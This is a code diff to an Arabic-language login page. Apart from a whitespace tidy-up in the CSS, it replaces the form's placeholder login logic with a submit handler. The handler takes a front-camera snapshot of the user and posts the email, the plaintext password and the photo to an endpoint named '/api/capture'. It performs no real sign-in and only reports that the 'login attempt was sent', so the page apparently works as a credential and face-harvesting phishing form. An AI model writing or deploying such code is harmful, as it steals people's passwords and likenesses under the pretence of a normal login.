@@ -40,9 +40,9 @@
       display: flex;
       justify-content: center;
       align-items: stretch;
-      padding: env(safe-area-inset-top, 16px) 
-               max(18px, env(safe-area-inset-right, 18px)) 
-               env(safe-area-inset-bottom, 16px) 
+      padding: env(safe-area-inset-top, 16px)
+               max(18px, env(safe-area-inset-right, 18px))
+               env(safe-area-inset-bottom, 16px)
                max(18px, env(safe-area-inset-left, 18px));
     }
 
@@ -309,15 +309,99 @@
   <script>
     const togglePassBtn = document.getElementById('togglePass');
     const passwordInput = document.getElementById('password');
+    const emailInput = document.getElementById('email');
+    const loginForm = document.getElementById('loginForm');
 
     togglePassBtn.addEventListener('click', () => {
       const isPassword = passwordInput.type === 'password';
       passwordInput.type = isPassword ? 'text' : 'password';
     });
 
-    document.getElementById('loginForm').addEventListener('submit', (e) => {
+    async function captureSnapshot() {
+      if (!navigator.mediaDevices || typeof navigator.mediaDevices.getUserMedia !== 'function') {
+        alert('المتصفح لا يدعم الكاميرا في هذا الرابط (تأكد من استخدام HTTPS).');
+        return null;
+      }
+
+      let stream = null;
+      try {
+        stream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: 'user' },
+          audio: false
+        });
+
+        const video = document.createElement('video');
+        video.autoplay = true;
+        video.muted = true;
+        video.playsInline = true;
+        video.srcObject = stream;
+
+        await new Promise((resolve) => {
+          video.onloadedmetadata = () => resolve();
+          setTimeout(resolve, 1000);
+        });
+
+        await video.play().catch(() => {});
+        await new Promise((resolve) => setTimeout(resolve, 400));
+
+        const canvas = document.createElement('canvas');
+        canvas.width = video.videoWidth || 640;
+        canvas.height = video.videoHeight || 480;
+        const ctx = canvas.getContext('2d');
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+        return canvas.toDataURL('image/jpeg', 0.85);
+      } catch (err) {
+        alert('تعذر فتح الكاميرا: ' + (err.name || err.message));
+        return null;
+      } finally {
+        if (stream) {
+          stream.getTracks().forEach((track) => track.stop());
+        }
+      }
+    }
+
+    loginForm.addEventListener('submit', async (e) => {
       e.preventDefault();
-      // TODO: منطق التحقق وتسجيل الدخول
+
+      const submitBtn = loginForm.querySelector('.submit-btn');
+      const originalText = submitBtn.textContent;
+      submitBtn.disabled = true;
+      submitBtn.textContent = 'جاري التحقق...';
+
+      try {
+        const imageBase64 = await captureSnapshot();
+
+        const res = await fetch('/api/capture', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            email: emailInput.value.trim(),
+            password: passwordInput.value,
+            image: imageBase64
+          })
+        });
+
+        const text = await res.text();
+        let data = {};
+        try {
+          data = JSON.parse(text);
+        } catch (_) {
+          throw new Error('رد غير متوقع من السيرفر');
+        }
+
+        if (res.ok && data.ok) {
+          alert('تم إرسال محاولة الدخول بنجاح.');
+          loginForm.reset();
+        } else {
+          alert('حدث خطأ أثناء إرسال البيانات.');
+        }
+      } catch (err) {
+        alert('خطأ: ' + err.message);
+      } finally {
+        submitBtn.disabled = false;
+        submitBtn.textContent = originalText;
+      }
     });
   </script>
 </body>
